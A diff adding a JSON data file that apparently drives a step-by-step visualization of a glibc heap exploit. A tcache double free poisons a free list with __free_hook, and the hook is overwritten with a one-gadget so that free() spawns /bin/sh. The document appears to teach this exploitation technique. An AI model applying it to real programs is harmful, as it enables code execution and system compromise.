@@ -1,0 +1,165 @@
+{
+  "chainLabel": "The free list in this step",
+  "legend": [
+    ["write", "just written"],
+    ["read", "read or called"],
+    ["mark", "in a free list"]
+  ],
+  "sections": [
+    {
+      "title": "Chunk A in the name buffer, after the leak",
+      "rows": [
+        {
+          "key": "a68",
+          "label": "0x602068",
+          "value": "0x501",
+          "note": "<b>size 0x500</b>, fake chunk A"
+        },
+        {
+          "key": "a70",
+          "label": "0x602070",
+          "value": "0x1555551ebca0",
+          "note": "<b>fd</b> → unsorted bin"
+        },
+        {
+          "key": "a78",
+          "label": "0x602078",
+          "value": "0x1555551ebca0",
+          "note": "<b>bk</b> → unsorted bin"
+        },
+        {
+          "key": "ptr",
+          "label": "0x602088",
+          "value": "0x0",
+          "note": "<b>ptr</b>: cleared"
+        }
+      ]
+    },
+    {
+      "title": "libc, offset from its base",
+      "rows": [
+        {
+          "key": "hook",
+          "label": "+0x3ed8e8",
+          "value": "0x0",
+          "note": "<b>__free_hook</b>"
+        }
+      ]
+    },
+    {
+      "title": "Stack, when the hook is called",
+      "rows": [
+        {
+          "key": "arg",
+          "label": "rsp+0x40",
+          "note": "not measured yet"
+        }
+      ]
+    },
+    {
+      "title": "Free lists: the first entry",
+      "rows": [
+        {
+          "key": "t80",
+          "label": "[0x80]",
+          "note": "empty"
+        },
+        {
+          "key": "uns",
+          "label": "unsorted",
+          "value": "0x602060",
+          "note": "fake chunk A"
+        }
+      ]
+    }
+  ],
+  "phases": [
+    {
+      "label": "__free_hook",
+      "tone": "info",
+      "steps": [
+        {
+          "label": "poison",
+          "title": "Poison [0x80] with __free_hook",
+          "code": "ptr = malloc(0x70)        <b>; cut from A: 0x602070</b>\nfree(ptr); free(ptr)\nptr = malloc(0x70)        <b>; p64(__free_hook)</b>",
+          "values": [
+            ["next", "__free_hook", true],
+            ["frees used", "7 of 8", true]
+          ],
+          "body": "This is the same step as in the first trace. tcache <code>[0x80]</code> is empty, so <code>malloc</code> cuts the chunk from the front of A.",
+          "chain": [
+            {
+              "label": "[0x80]",
+              "sub": "count 1"
+            },
+            {
+              "label": "chunk",
+              "sub": "0x602070"
+            },
+            {
+              "label": "__free_hook",
+              "sub": "0x1555551ed8e8",
+              "tone": "danger"
+            }
+          ],
+          "tags": {
+            "a70": "ptr"
+          },
+          "set": {
+            "a68": ["0x81", "size 0x80, cut from A"],
+            "a70": ["0x1555551ed8e8", "<b>next</b> → __free_hook"],
+            "a78": ["0x1555551ec0d0", "old list pointer"],
+            "ptr": ["0x602070", "<b>ptr</b> → 0x602070"],
+            "t80": ["0x602070", "count 1: chunk → <b>__free_hook</b>"],
+            "uns": ["0x6020e0", "the rest of A"]
+          }
+        },
+        {
+          "label": "hook",
+          "title": "__free_hook = one gadget",
+          "code": "malloc(0x70)              <b>; 0x602070 again</b>\nptr = malloc(0x70)        <b>; __free_hook</b>\nread_str(ptr, 0x60)       <b>; p64(libc + 0x4f322)</b>",
+          "values": [
+            ["__free_hook", "one gadget", true],
+            ["ptr", "__free_hook", true]
+          ],
+          "body": "This address is in <code>do_system</code>, where it prepares <code>execve(\"/bin/sh\", ...)</code>. The string is already in libc, so we do not write a command.",
+          "tags": {
+            "hook": "ptr"
+          },
+          "set": {
+            "a70": ["\"deadbeef\"", "data"],
+            "ptr": ["0x1555551ed8e8", "<b>ptr</b> → __free_hook"],
+            "hook": [
+              "0x155554e4f322",
+              "<b>__free_hook</b> = <b>one gadget</b>"
+            ],
+            "t80": [null, "count −1: empty"]
+          }
+        }
+      ]
+    },
+    {
+      "label": "Shell",
+      "tone": "success",
+      "steps": [
+        {
+          "label": "shell",
+          "title": "free(ptr): jump to the gadget",
+          "code": "libc+0x4f322:\n  mov  rax, [environ pointer]\n  lea  rdi, \"/bin/sh\"\n  lea  rsi, [rsp+0x40]    <b>; argv</b>\n  mov  rdx, [rax]\n  call execve",
+          "values": [
+            ["rip", "libc + 0x4f322", true],
+            ["rsp", "0x7fffffffc488"],
+            ["[rsp+0x40]", "0", true],
+            ["frees used", "8 of 8", true]
+          ],
+          "body": "The gadget sets <code>rdi</code> itself, so <code>ptr</code> does not matter. But it uses <code>rsp+0x40</code> as <code>argv</code>. Here, the value is 0, which is a valid empty <code>argv</code>.",
+          "note": "We do not control this value. It only happens to be 0 in this program.",
+          "read": ["hook", "arg"],
+          "set": {
+            "arg": ["0x0", "argv[0] = <b>NULL</b>"]
+          }
+        }
+      ]
+    }
+  ]
+}
